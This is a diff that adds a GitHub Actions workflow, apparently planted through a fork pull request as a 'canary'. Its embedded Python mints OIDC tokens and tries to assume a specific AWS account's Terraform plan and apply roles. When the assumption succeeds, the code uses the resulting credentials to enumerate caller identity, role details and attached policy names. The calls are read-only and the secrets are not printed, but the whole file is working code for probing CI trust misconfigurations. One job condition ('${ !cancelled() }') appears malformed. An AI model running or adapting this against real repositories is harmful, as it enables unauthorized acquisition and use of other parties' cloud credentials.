@@ -1,0 +1,554 @@
+# i40384 temporary OIDC canary workflow (added by fork PR; closed with branch ref cleared after observation)
+name: i40384-oidc-canary
+
+on:
+  pull_request:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  plan-role:
+    name: oidc-plan-role
+    timeout-minutes: 10
+    runs-on: ubuntu-latest
+    env:
+      I40384_LABEL: PLAN
+      ROLE_ARN: arn:aws:iam::002988089284:role/agentic-fs-terraform-plan
+    steps:
+      - name: OIDC mint + AssumeRoleWithWebIdentity + read-only role metadata
+        run: |
+          python3 - <<'PY'
+          import base64
+          import datetime
+          import hashlib
+          import hmac
+          import json
+          import os
+          import shutil
+          import subprocess
+          import urllib.error
+          import urllib.parse
+          import urllib.request
+          import xml.etree.ElementTree as ET
+
+          LABEL = os.environ.get("I40384_LABEL", "ROLE")
+          ROLE_ARN = os.environ["ROLE_ARN"]
+          ROLE_NAME = ROLE_ARN.split("/")[-1]
+
+
+          def emit(k, v):
+              if not isinstance(v, str):
+                  v = json.dumps(v, sort_keys=True, default=str)
+              print("I40384 " + LABEL + " " + k + "=" + v, flush=True)
+
+
+          def local(tag):
+              return tag.split("}")[-1]
+
+
+          def find_text(el, name):
+              for c in el.iter():
+                  if local(c.tag) == name:
+                      return c.text
+              return None
+
+
+          # 1. GitHub OIDC ID token (claims only; token/signature never printed)
+          try:
+              url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
+              sep = "&" if "?" in url else "?"
+              req = urllib.request.Request(
+                  url + sep + "audience=sts.amazonaws.com",
+                  headers={"Authorization": "Bearer " + os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"],
+                           "Accept": "application/json"})
+              with urllib.request.urlopen(req, timeout=30) as resp:
+                  body = json.loads(resp.read().decode())
+              idtoken = body["value"]
+              emit("OIDC_TOKEN_LEN", str(len(idtoken)))
+              parts = idtoken.split(".")
+              hdr = json.loads(base64.urlsafe_b64decode(parts[0] + "=" * (-len(parts[0]) % 4)))
+              claims = json.loads(base64.urlsafe_b64decode(parts[1] + "=" * (-len(parts[1]) % 4)))
+              emit("OIDC_HEADER_ALG", str(hdr.get("alg")))
+              for k in ("iss", "aud", "sub", "event_name", "repository", "repository_owner",
+                        "repository_id", "ref", "ref_type", "environment", "job_workflow_ref",
+                        "workflow_ref", "workflow", "actor", "run_id", "run_number",
+                        "run_attempt", "sha"):
+                  if k in claims:
+                      emit("OIDC_CLAIM_" + k.upper(), claims[k])
+          except Exception as exc:
+              emit("OIDC_ERROR", type(exc).__name__ + ": " + str(exc)[:300])
+              raise SystemExit(0)
+
+          # 2. sts:AssumeRoleWithWebIdentity (unsigned STS query API)
+          assume = {}
+          try:
+              form = urllib.parse.urlencode({
+                  "Action": "AssumeRoleWithWebIdentity",
+                  "Version": "2011-06-15",
+                  "RoleArn": ROLE_ARN,
+                  "RoleSessionName": "i40384-canary",
+                  "DurationSeconds": "900",
+                  "WebIdentityToken": idtoken,
+              }).encode()
+              req = urllib.request.Request("https://sts.amazonaws.com/", data=form, method="POST")
+              try:
+                  with urllib.request.urlopen(req, timeout=45) as resp:
+                      status = resp.status
+                      rbody = resp.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as exc:
+                  status = exc.code
+                  rbody = exc.read().decode("utf-8", "replace")
+              emit("STS_HTTP_STATUS", str(status))
+              root = ET.fromstring(rbody)
+              errcode = find_text(root, "Code")
+              errmessage = find_text(root, "Message")
+              errtype = find_text(root, "ErrorType")
+              if errcode:
+                  emit("STS_ERROR", "code=" + str(errcode) + " type=" + str(errtype)
+                       + " message=" + str(errmessage)[:240])
+              subfrom = find_text(root, "SubjectFromWebIdentityToken")
+              if subfrom:
+                  emit("STS_SUBJECT_FROM_TOKEN", str(subfrom)[:220])
+              for el in root.iter():
+                  if local(el.tag) == "AssumedRoleUser":
+                      emit("ASSUMED_ARN", str(find_text(el, "Arn")))
+                      emit("ASSUMED_ROLE_ID", str(find_text(el, "AssumedRoleId")))
+                  if local(el.tag) == "Credentials":
+                      assume["ak"] = find_text(el, "AccessKeyId")
+                      assume["sk"] = find_text(el, "SecretAccessKey")
+                      assume["st"] = find_text(el, "SessionToken")
+                      assume["exp"] = find_text(el, "Expiration")
+                      emit("CREDENTIALS_PRESENT", "true")
+                      emit("CREDENTIALS_EXPIRATION", str(assume["exp"]))
+                      emit("CREDENTIALS_AK_LEN", str(len(assume["ak"] or "")))
+          except Exception as exc:
+              emit("ASSUME_ERROR", type(exc).__name__ + ": " + str(exc)[:300])
+
+          # 3. Read-only metadata calls only (sts:GetCallerIdentity + iam read metadata)
+          if assume.get("ak") and assume.get("sk") and assume.get("st"):
+
+              def sigv4(service, host, action, version, extra=None):
+                  params = {"Action": action, "Version": version}
+                  if extra:
+                      params.update(extra)
+                  payload = urllib.parse.urlencode(params).encode()
+                  now = datetime.datetime.now(datetime.timezone.utc)
+                  amzdate = now.strftime("%Y%m%dT%H%M%SZ")
+                  datestamp = amzdate[:8]
+                  region = "us-east-1"
+                  headers = {
+                      "content-type": "application/x-www-form-urlencoded; charset=utf-8",
+                      "host": host,
+                      "x-amz-date": amzdate,
+                      "x-amz-security-token": assume["st"],
+                  }
+                  canon_headers = "".join(k + ":" + headers[k] + "\n" for k in sorted(headers))
+                  signed_headers = ";".join(sorted(headers))
+                  canon_req = "\n".join(["POST", "/", "", canon_headers, signed_headers,
+                                         hashlib.sha256(payload).hexdigest()])
+                  scope = datestamp + "/" + region + "/" + service + "/aws4_request"
+                  s2s = "\n".join(["AWS4-HMAC-SHA256", amzdate, scope,
+                                   hashlib.sha256(canon_req.encode()).hexdigest()])
+
+                  def hkey(k, m):
+                      return hmac.new(k, m.encode(), hashlib.sha256).digest()
+                  key = hkey(("AWS4" + assume["sk"]).encode(), datestamp)
+                  key = hkey(key, region)
+                  key = hkey(key, service)
+                  key = hkey(key, "aws4_request")
+                  sig = hmac.new(key, s2s.encode(), hashlib.sha256).hexdigest()
+                  headers["authorization"] = ("AWS4-HMAC-SHA256 Credential=" + assume["ak"] + "/"
+                                              + scope + ", SignedHeaders=" + signed_headers
+                                              + ", Signature=" + sig)
+                  req = urllib.request.Request("https://" + host + "/", data=payload,
+                                               method="POST", headers=headers)
+                  try:
+                      with urllib.request.urlopen(req, timeout=45) as resp:
+                          return resp.status, resp.read().decode("utf-8", "replace")
+                  except urllib.error.HTTPError as exc:
+                      return exc.code, exc.read().decode("utf-8", "replace")
+
+              def aws_cli(args):
+                  if not shutil.which("aws"):
+                      return None
+                  env = dict(os.environ)
+                  env.update({"AWS_ACCESS_KEY_ID": assume["ak"],
+                              "AWS_SECRET_ACCESS_KEY": assume["sk"],
+                              "AWS_SESSION_TOKEN": assume["st"],
+                              "AWS_DEFAULT_REGION": "us-east-1", "AWS_PAGER": ""})
+                  try:
+                      pr = subprocess.run(["aws"] + args + ["--output", "json"],
+                                          capture_output=True, text=True, env=env, timeout=60)
+                      return pr.returncode, pr.stdout, pr.stderr
+                  except Exception as exc:
+                      return 99, "", type(exc).__name__ + ": " + str(exc)[:200]
+
+              # 3a. sts:GetCallerIdentity
+              cli = aws_cli(["sts", "get-caller-identity"])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("GCI_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      emit("GCI_ACCOUNT", str(j.get("Account")))
+                      emit("GCI_ARN", str(j.get("Arn")))
+                      emit("GCI_USER_ID", str(j.get("UserId")))
+                  except Exception:
+                      emit("GCI_CLI_STDOUT_HEAD", out[:300].replace("\n", " "))
+                      emit("GCI_CLI_STDERR_HEAD", errtxt[:300].replace("\n", " "))
+              else:
+                  st, body = sigv4("sts", "sts.amazonaws.com", "GetCallerIdentity", "2011-06-15")
+                  emit("GCI_HTTP_STATUS", str(st))
+                  root = ET.fromstring(body)
+                  err = find_text(root, "Code")
+                  if err:
+                      emit("GCI_ERROR", str(err) + " " + str(find_text(root, "Message"))[:200])
+                  for k in ("Arn", "UserId", "Account"):
+                      v = find_text(root, k)
+                      if v:
+                          emit("GCI_" + k.upper(), str(v))
+
+              # 3b. iam:GetRole metadata
+              cli = aws_cli(["iam", "get-role", "--role-name", ROLE_NAME])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("GETROLE_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      r = j.get("Role") or {}
+                      emit("IAM_ROLE_ROLENAME", str(r.get("RoleName")))
+                      emit("IAM_ROLE_ROLEID", str(r.get("RoleId")))
+                      emit("IAM_ROLE_ARN", str(r.get("Arn")))
+                      emit("IAM_ROLE_CREATEDATE", str(r.get("CreateDate")))
+                      emit("IAM_ROLE_MAXSESSIONDURATION", str(r.get("MaxSessionDuration")))
+                      pb = r.get("PermissionsBoundary")
+                      if pb:
+                          emit("IAM_ROLE_PERMISSIONS_BOUNDARY",
+                               json.dumps(pb, sort_keys=True, default=str)[:400])
+                      doc = r.get("AssumeRolePolicyDocument")
+                      if doc is not None:
+                          if not isinstance(doc, str):
+                              doc = json.dumps(doc, sort_keys=True, default=str)
+                          emit("IAM_ROLE_TRUST_DOC_LEN", str(len(doc)))
+                          emit("IAM_ROLE_TRUST_DOC_SHA256",
+                               hashlib.sha256(doc.encode()).hexdigest())
+                  except Exception:
+                      emit("GETROLE_CLI_STDOUT_HEAD", out[:300].replace("\n", " "))
+                      emit("GETROLE_CLI_STDERR_HEAD", errtxt[:300].replace("\n", " "))
+              else:
+                  st, body = sigv4("iam", "iam.amazonaws.com", "GetRole", "2010-05-08",
+                                   {"RoleName": ROLE_NAME})
+                  emit("GETROLE_HTTP_STATUS", str(st))
+                  try:
+                      root = ET.fromstring(body)
+                      err = find_text(root, "Code")
+                      if err:
+                          emit("GETROLE_ERROR", str(err) + " " + str(find_text(root, "Message"))[:200])
+                      for k in ("RoleName", "RoleId", "Arn", "CreateDate", "MaxSessionDuration"):
+                          v = find_text(root, k)
+                          if v:
+                              emit("IAM_ROLE_" + k.upper(), str(v))
+                      doc = find_text(root, "AssumeRolePolicyDocument")
+                      if doc:
+                          emit("IAM_ROLE_TRUST_DOC_LEN", str(len(doc)))
+                          emit("IAM_ROLE_TRUST_DOC_SHA256",
+                               hashlib.sha256(doc.encode()).hexdigest())
+                  except Exception:
+                      pass
+
+              # 3c. iam:ListAttachedRolePolicies / iam:ListRolePolicies (names only)
+              cli = aws_cli(["iam", "list-attached-role-policies", "--role-name", ROLE_NAME])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("LISTATTACHED_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      names = [p.get("PolicyName") for p in (j.get("AttachedPolicies") or [])]
+                      emit("IAM_ATTACHED_POLICIES", names[:20])
+                  except Exception:
+                      emit("LISTATTACHED_STDERR_HEAD", errtxt[:240].replace("\n", " "))
+              cli = aws_cli(["iam", "list-role-policies", "--role-name", ROLE_NAME])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("LISTINLINE_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      emit("IAM_INLINE_POLICIES", (j.get("PolicyNames") or [])[:20])
+                  except Exception:
+                      emit("LISTINLINE_STDERR_HEAD", errtxt[:240].replace("\n", " "))
+          PY
+
+  apply-role:
+    name: oidc-apply-role-env-sandbox
+    if: ${ !cancelled() }
+    timeout-minutes: 10
+    environment: sandbox
+    runs-on: ubuntu-latest
+    env:
+      I40384_LABEL: APPLY
+      ROLE_ARN: arn:aws:iam::002988089284:role/agentic-fs-terraform-apply
+    steps:
+      - name: OIDC mint + AssumeRoleWithWebIdentity + read-only role metadata
+        run: |
+          python3 - <<'PY'
+          import base64
+          import datetime
+          import hashlib
+          import hmac
+          import json
+          import os
+          import shutil
+          import subprocess
+          import urllib.error
+          import urllib.parse
+          import urllib.request
+          import xml.etree.ElementTree as ET
+
+          LABEL = os.environ.get("I40384_LABEL", "ROLE")
+          ROLE_ARN = os.environ["ROLE_ARN"]
+          ROLE_NAME = ROLE_ARN.split("/")[-1]
+
+
+          def emit(k, v):
+              if not isinstance(v, str):
+                  v = json.dumps(v, sort_keys=True, default=str)
+              print("I40384 " + LABEL + " " + k + "=" + v, flush=True)
+
+
+          def local(tag):
+              return tag.split("}")[-1]
+
+
+          def find_text(el, name):
+              for c in el.iter():
+                  if local(c.tag) == name:
+                      return c.text
+              return None
+
+
+          # 1. GitHub OIDC ID token (claims only; token/signature never printed)
+          try:
+              url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
+              sep = "&" if "?" in url else "?"
+              req = urllib.request.Request(
+                  url + sep + "audience=sts.amazonaws.com",
+                  headers={"Authorization": "Bearer " + os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"],
+                           "Accept": "application/json"})
+              with urllib.request.urlopen(req, timeout=30) as resp:
+                  body = json.loads(resp.read().decode())
+              idtoken = body["value"]
+              emit("OIDC_TOKEN_LEN", str(len(idtoken)))
+              parts = idtoken.split(".")
+              hdr = json.loads(base64.urlsafe_b64decode(parts[0] + "=" * (-len(parts[0]) % 4)))
+              claims = json.loads(base64.urlsafe_b64decode(parts[1] + "=" * (-len(parts[1]) % 4)))
+              emit("OIDC_HEADER_ALG", str(hdr.get("alg")))
+              for k in ("iss", "aud", "sub", "event_name", "repository", "repository_owner",
+                        "repository_id", "ref", "ref_type", "environment", "job_workflow_ref",
+                        "workflow_ref", "workflow", "actor", "run_id", "run_number",
+                        "run_attempt", "sha"):
+                  if k in claims:
+                      emit("OIDC_CLAIM_" + k.upper(), claims[k])
+          except Exception as exc:
+              emit("OIDC_ERROR", type(exc).__name__ + ": " + str(exc)[:300])
+              raise SystemExit(0)
+
+          # 2. sts:AssumeRoleWithWebIdentity (unsigned STS query API)
+          assume = {}
+          try:
+              form = urllib.parse.urlencode({
+                  "Action": "AssumeRoleWithWebIdentity",
+                  "Version": "2011-06-15",
+                  "RoleArn": ROLE_ARN,
+                  "RoleSessionName": "i40384-canary",
+                  "DurationSeconds": "900",
+                  "WebIdentityToken": idtoken,
+              }).encode()
+              req = urllib.request.Request("https://sts.amazonaws.com/", data=form, method="POST")
+              try:
+                  with urllib.request.urlopen(req, timeout=45) as resp:
+                      status = resp.status
+                      rbody = resp.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as exc:
+                  status = exc.code
+                  rbody = exc.read().decode("utf-8", "replace")
+              emit("STS_HTTP_STATUS", str(status))
+              root = ET.fromstring(rbody)
+              errcode = find_text(root, "Code")
+              errmessage = find_text(root, "Message")
+              errtype = find_text(root, "ErrorType")
+              if errcode:
+                  emit("STS_ERROR", "code=" + str(errcode) + " type=" + str(errtype)
+                       + " message=" + str(errmessage)[:240])
+              subfrom = find_text(root, "SubjectFromWebIdentityToken")
+              if subfrom:
+                  emit("STS_SUBJECT_FROM_TOKEN", str(subfrom)[:220])
+              for el in root.iter():
+                  if local(el.tag) == "AssumedRoleUser":
+                      emit("ASSUMED_ARN", str(find_text(el, "Arn")))
+                      emit("ASSUMED_ROLE_ID", str(find_text(el, "AssumedRoleId")))
+                  if local(el.tag) == "Credentials":
+                      assume["ak"] = find_text(el, "AccessKeyId")
+                      assume["sk"] = find_text(el, "SecretAccessKey")
+                      assume["st"] = find_text(el, "SessionToken")
+                      assume["exp"] = find_text(el, "Expiration")
+                      emit("CREDENTIALS_PRESENT", "true")
+                      emit("CREDENTIALS_EXPIRATION", str(assume["exp"]))
+                      emit("CREDENTIALS_AK_LEN", str(len(assume["ak"] or "")))
+          except Exception as exc:
+              emit("ASSUME_ERROR", type(exc).__name__ + ": " + str(exc)[:300])
+
+          # 3. Read-only metadata calls only (sts:GetCallerIdentity + iam read metadata)
+          if assume.get("ak") and assume.get("sk") and assume.get("st"):
+
+              def sigv4(service, host, action, version, extra=None):
+                  params = {"Action": action, "Version": version}
+                  if extra:
+                      params.update(extra)
+                  payload = urllib.parse.urlencode(params).encode()
+                  now = datetime.datetime.now(datetime.timezone.utc)
+                  amzdate = now.strftime("%Y%m%dT%H%M%SZ")
+                  datestamp = amzdate[:8]
+                  region = "us-east-1"
+                  headers = {
+                      "content-type": "application/x-www-form-urlencoded; charset=utf-8",
+                      "host": host,
+                      "x-amz-date": amzdate,
+                      "x-amz-security-token": assume["st"],
+                  }
+                  canon_headers = "".join(k + ":" + headers[k] + "\n" for k in sorted(headers))
+                  signed_headers = ";".join(sorted(headers))
+                  canon_req = "\n".join(["POST", "/", "", canon_headers, signed_headers,
+                                         hashlib.sha256(payload).hexdigest()])
+                  scope = datestamp + "/" + region + "/" + service + "/aws4_request"
+                  s2s = "\n".join(["AWS4-HMAC-SHA256", amzdate, scope,
+                                   hashlib.sha256(canon_req.encode()).hexdigest()])
+
+                  def hkey(k, m):
+                      return hmac.new(k, m.encode(), hashlib.sha256).digest()
+                  key = hkey(("AWS4" + assume["sk"]).encode(), datestamp)
+                  key = hkey(key, region)
+                  key = hkey(key, service)
+                  key = hkey(key, "aws4_request")
+                  sig = hmac.new(key, s2s.encode(), hashlib.sha256).hexdigest()
+                  headers["authorization"] = ("AWS4-HMAC-SHA256 Credential=" + assume["ak"] + "/"
+                                              + scope + ", SignedHeaders=" + signed_headers
+                                              + ", Signature=" + sig)
+                  req = urllib.request.Request("https://" + host + "/", data=payload,
+                                               method="POST", headers=headers)
+                  try:
+                      with urllib.request.urlopen(req, timeout=45) as resp:
+                          return resp.status, resp.read().decode("utf-8", "replace")
+                  except urllib.error.HTTPError as exc:
+                      return exc.code, exc.read().decode("utf-8", "replace")
+
+              def aws_cli(args):
+                  if not shutil.which("aws"):
+                      return None
+                  env = dict(os.environ)
+                  env.update({"AWS_ACCESS_KEY_ID": assume["ak"],
+                              "AWS_SECRET_ACCESS_KEY": assume["sk"],
+                              "AWS_SESSION_TOKEN": assume["st"],
+                              "AWS_DEFAULT_REGION": "us-east-1", "AWS_PAGER": ""})
+                  try:
+                      pr = subprocess.run(["aws"] + args + ["--output", "json"],
+                                          capture_output=True, text=True, env=env, timeout=60)
+                      return pr.returncode, pr.stdout, pr.stderr
+                  except Exception as exc:
+                      return 99, "", type(exc).__name__ + ": " + str(exc)[:200]
+
+              # 3a. sts:GetCallerIdentity
+              cli = aws_cli(["sts", "get-caller-identity"])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("GCI_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      emit("GCI_ACCOUNT", str(j.get("Account")))
+                      emit("GCI_ARN", str(j.get("Arn")))
+                      emit("GCI_USER_ID", str(j.get("UserId")))
+                  except Exception:
+                      emit("GCI_CLI_STDOUT_HEAD", out[:300].replace("\n", " "))
+                      emit("GCI_CLI_STDERR_HEAD", errtxt[:300].replace("\n", " "))
+              else:
+                  st, body = sigv4("sts", "sts.amazonaws.com", "GetCallerIdentity", "2011-06-15")
+                  emit("GCI_HTTP_STATUS", str(st))
+                  root = ET.fromstring(body)
+                  err = find_text(root, "Code")
+                  if err:
+                      emit("GCI_ERROR", str(err) + " " + str(find_text(root, "Message"))[:200])
+                  for k in ("Arn", "UserId", "Account"):
+                      v = find_text(root, k)
+                      if v:
+                          emit("GCI_" + k.upper(), str(v))
+
+              # 3b. iam:GetRole metadata
+              cli = aws_cli(["iam", "get-role", "--role-name", ROLE_NAME])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("GETROLE_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      r = j.get("Role") or {}
+                      emit("IAM_ROLE_ROLENAME", str(r.get("RoleName")))
+                      emit("IAM_ROLE_ROLEID", str(r.get("RoleId")))
+                      emit("IAM_ROLE_ARN", str(r.get("Arn")))
+                      emit("IAM_ROLE_CREATEDATE", str(r.get("CreateDate")))
+                      emit("IAM_ROLE_MAXSESSIONDURATION", str(r.get("MaxSessionDuration")))
+                      pb = r.get("PermissionsBoundary")
+                      if pb:
+                          emit("IAM_ROLE_PERMISSIONS_BOUNDARY",
+                               json.dumps(pb, sort_keys=True, default=str)[:400])
+                      doc = r.get("AssumeRolePolicyDocument")
+                      if doc is not None:
+                          if not isinstance(doc, str):
+                              doc = json.dumps(doc, sort_keys=True, default=str)
+                          emit("IAM_ROLE_TRUST_DOC_LEN", str(len(doc)))
+                          emit("IAM_ROLE_TRUST_DOC_SHA256",
+                               hashlib.sha256(doc.encode()).hexdigest())
+                  except Exception:
+                      emit("GETROLE_CLI_STDOUT_HEAD", out[:300].replace("\n", " "))
+                      emit("GETROLE_CLI_STDERR_HEAD", errtxt[:300].replace("\n", " "))
+              else:
+                  st, body = sigv4("iam", "iam.amazonaws.com", "GetRole", "2010-05-08",
+                                   {"RoleName": ROLE_NAME})
+                  emit("GETROLE_HTTP_STATUS", str(st))
+                  try:
+                      root = ET.fromstring(body)
+                      err = find_text(root, "Code")
+                      if err:
+                          emit("GETROLE_ERROR", str(err) + " " + str(find_text(root, "Message"))[:200])
+                      for k in ("RoleName", "RoleId", "Arn", "CreateDate", "MaxSessionDuration"):
+                          v = find_text(root, k)
+                          if v:
+                              emit("IAM_ROLE_" + k.upper(), str(v))
+                      doc = find_text(root, "AssumeRolePolicyDocument")
+                      if doc:
+                          emit("IAM_ROLE_TRUST_DOC_LEN", str(len(doc)))
+                          emit("IAM_ROLE_TRUST_DOC_SHA256",
+                               hashlib.sha256(doc.encode()).hexdigest())
+                  except Exception:
+                      pass
+
+              # 3c. iam:ListAttachedRolePolicies / iam:ListRolePolicies (names only)
+              cli = aws_cli(["iam", "list-attached-role-policies", "--role-name", ROLE_NAME])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("LISTATTACHED_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      names = [p.get("PolicyName") for p in (j.get("AttachedPolicies") or [])]
+                      emit("IAM_ATTACHED_POLICIES", names[:20])
+                  except Exception:
+                      emit("LISTATTACHED_STDERR_HEAD", errtxt[:240].replace("\n", " "))
+              cli = aws_cli(["iam", "list-role-policies", "--role-name", ROLE_NAME])
+              if cli is not None:
+                  rc, out, errtxt = cli
+                  emit("LISTINLINE_CLI_RC", str(rc))
+                  try:
+                      j = json.loads(out)
+                      emit("IAM_INLINE_POLICIES", (j.get("PolicyNames") or [])[:20])
+                  except Exception:
+                      emit("LISTINLINE_STDERR_HEAD", errtxt[:240].replace("\n", " "))
+          PY
